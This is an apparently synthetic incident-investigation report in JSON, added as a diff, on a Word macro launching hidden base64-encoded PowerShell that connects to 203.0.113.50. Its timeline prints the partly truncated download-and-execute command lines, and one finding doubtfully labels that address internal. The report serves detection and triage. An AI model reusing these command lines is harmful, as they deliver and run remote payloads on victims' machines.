@@ -1,0 +1,297 @@
+{
+ "investigation_id": "inv-encoded_powershell_download-20261127T145735Z",
+ "dataset": "encoded_powershell_download",
+ "question": "What happened and what should be done?",
+ "summary": "11 validated/disputed finding(s), 5 of medium or higher severity, over 4 events in dataset 'encoded_powershell_download'. Verdict: malicious_activity_likely.",
+ "verdict": "malicious_activity_likely",
+ "findings": [
+  {
+   "finding_id": "F-151ec043d791",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1059.001 PowerShell",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "attack:T1059.001#0"
+   ],
+   "attack_ids": [
+    "T1059.001"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-1d3306a60421",
+   "agent": "detection",
+   "kind": "detection_coverage",
+   "claim": "Existing Sigma rules tagged T1027 relevant to 'encoded_powershell': Base64 Encoded PowerShell Command Detected; PowerShell Base64 Encoded WMI Classes; PowerShell Base64 Encoded Reflective Assembly Load",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "sigma:e32d4572-9826-4738-b651-95fa63747e8a#0",
+    "sigma:1816994b-42e1-4fb1-afd2-134d88184f71#1",
+    "sigma:62b7ccc9-23b4-471e-aa15-6da3663c4d59#0"
+   ],
+   "attack_ids": [
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-2dafb198c5f5",
+   "agent": "forensics",
+   "kind": "suspicious_lineage",
+   "claim": "Suspicious process lineage ws02|5200|1 -> ws02|5244|2: encoded PowerShell command; hidden window style; download/execute cradle pattern",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [],
+   "attack_ids": [],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-3cfae2137051",
+   "agent": "forensics",
+   "kind": "encoded_powershell",
+   "claim": "Encoded PowerShell command: encoded PowerShell command; hidden window style; download/execute cradle pattern [host=ws02, process=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe]",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [],
+   "attack_ids": [
+    "T1059.001",
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-52f53ba676c9",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1027 Obfuscated Files or Information",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [
+    "attack:T1027#0"
+   ],
+   "attack_ids": [
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-687b723c5b7d",
+   "agent": "detection",
+   "kind": "detection_coverage",
+   "claim": "Existing Sigma rules tagged T1059.001 relevant to 'encoded_powershell': Suspicious PowerShell Download and Execute Pattern; Suspicious PowerShell Invocations - Generic - PowerShell Module; Suspicious PowerShell Invocations - Generic",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "sigma:e6c54d94-498c-4562-a37c-b469d8e9a275#0",
+    "sigma:bbb80e91-5746-4fbe-8898-122e2cafdbf4#0",
+    "sigma:ed965133-513f-41d9-a441-e38076a0798f#0"
+   ],
+   "attack_ids": [
+    "T1059.001"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-8f5ae40fa7c5",
+   "agent": "forensics",
+   "kind": "encoded_powershell",
+   "claim": "Encoded PowerShell command: encoded PowerShell command; hidden window style; download/execute cradle pattern [host=ws02, process=C:\\Windows\\System32\\cmd.exe]",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [],
+   "attack_ids": [
+    "T1059.001",
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-991c937300e3",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1027 Obfuscated Files or Information",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "attack:T1027#0"
+   ],
+   "attack_ids": [
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-ae82ad00997e",
+   "agent": "forensics",
+   "kind": "process_network",
+   "claim": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (pid 5244) connected to 203.0.113.50:80 [host=ws02, process=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe]",
+   "severity": "medium",
+   "confidence": 0.6,
+   "event_uids": [
+    "encoded_powershell_download:3",
+    "encoded_powershell_download:4"
+   ],
+   "citations": [],
+   "attack_ids": [],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": [
+    "destination 203.0.113.50 is internal"
+   ]
+  },
+  {
+   "finding_id": "F-af6964f5f34f",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1059.001 PowerShell",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [
+    "attack:T1059.001#0"
+   ],
+   "attack_ids": [
+    "T1059.001"
+   ],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  },
+  {
+   "finding_id": "F-b20a11c86a43",
+   "agent": "forensics",
+   "kind": "suspicious_lineage",
+   "claim": "Suspicious process lineage ws02|4120|0 -> ws02|5200|1: Office application winword.exe spawned cmd.exe",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [],
+   "attack_ids": [],
+   "status": "validated",
+   "notes": [],
+   "alternative_explanations": []
+  }
+ ],
+ "rejected_findings": [],
+ "timeline_markdown": "| Time (UTC) | Host | Event | Notes | Ref |\n|---|---|---|---|---|\n| 2025-03-10 09:00:00 | ws02 | CORP\\dave started C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE (pid 4120) from C:\\Windows\\explorer.exe: \"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n invoice.docm |  | `encoded_powershell_download:1` |\n| 2025-03-10 09:01:00 | ws02 | CORP\\dave started C:\\Windows\\System32\\cmd.exe (pid 5200) from C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE: cmd.exe /c powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbw | encoded_powershell | `encoded_powershell_download:2` |\n| 2025-03-10 09:01:06 | ws02 | CORP\\dave started C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (pid 5244) from C:\\Windows\\System32\\cmd.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAU | encoded_powershell, process_network | `encoded_powershell_download:3` |\n| 2025-03-10 09:01:30 | ws02 | C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe connected to 203.0.113.50:80 | process_network | `encoded_powershell_download:4` |",
+ "recommendations": [
+  {
+   "action": "Investigate the parent application and the originating file; consider blocking Office child-process creation (ASR).",
+   "finding_ids": [
+    "F-2dafb198c5f5",
+    "F-b20a11c86a43"
+   ],
+   "mode": "recommendation_only"
+  },
+  {
+   "action": "Isolate the host for triage; collect the decoded command and parent document for analysis (do not execute).",
+   "finding_ids": [
+    "F-3cfae2137051",
+    "F-8f5ae40fa7c5"
+   ],
+   "mode": "recommendation_only"
+  },
+  {
+   "action": "Inspect the destination host/port from the originating process; consider egress filtering.",
+   "finding_ids": [
+    "F-ae82ad00997e"
+   ],
+   "mode": "recommendation_only"
+  }
+ ],
+ "limitations": [
+  "Confidence scores are heuristic, not calibrated probabilities.",
+  "Knowledge retrieval mode: sparse BM25 + exact identifiers only.",
+  "Sigma rules were mapped to techniques only; none were executed against the logs.",
+  "Some findings have plausible benign explanations (see alternative_explanations); the reviewer heuristics were designed with the synthetic scenarios in view and are not independently validated."
+ ],
+ "human_review": {
+  "approved": true,
+  "reviewer": "cli-auto",
+  "notes": "",
+  "rejected_finding_ids": []
+ },
+ "iterations": 1,
+ "agent_runs": [
+  {
+   "agent": "detection",
+   "iteration": 1,
+   "status": "ok",
+   "n_findings": 2,
+   "error": null,
+   "detail": {
+    "coverage_gaps": [],
+    "rules_executed": false
+   }
+  },
+  {
+   "agent": "forensics",
+   "iteration": 1,
+   "status": "ok",
+   "n_findings": 5,
+   "error": null,
+   "detail": {
+    "events": 4,
+    "correlations": 3,
+    "lineage_anomalies": 2
+   }
+  },
+  {
+   "agent": "threat_intel",
+   "iteration": 1,
+   "status": "ok",
+   "n_findings": 4,
+   "error": null,
+   "detail": {
+    "unresolved_techniques": []
+   }
+  }
+ ]
+}
